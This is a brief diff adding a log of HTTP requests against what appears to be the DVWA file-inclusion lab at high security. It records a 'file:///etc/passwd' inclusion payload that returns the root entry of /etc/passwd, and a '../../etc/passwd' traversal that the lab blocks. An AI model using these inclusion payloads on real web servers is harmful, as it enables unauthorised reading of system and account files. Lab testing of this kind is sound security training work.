@@ -1,0 +1,8 @@
+REQUEST:  GET /vulnerabilities/fi/?page=file:///etc/passwd
+Cookie:   PHPSESSID=…; security=high
+
+RESPONSE (verbatim excerpt):
+root:x:0:0:root:/root:/bin/bash
+
+REQUEST:  GET /vulnerabilities/fi/?page=../../etc/passwd   (blocked at high)
+ERROR: File not found!
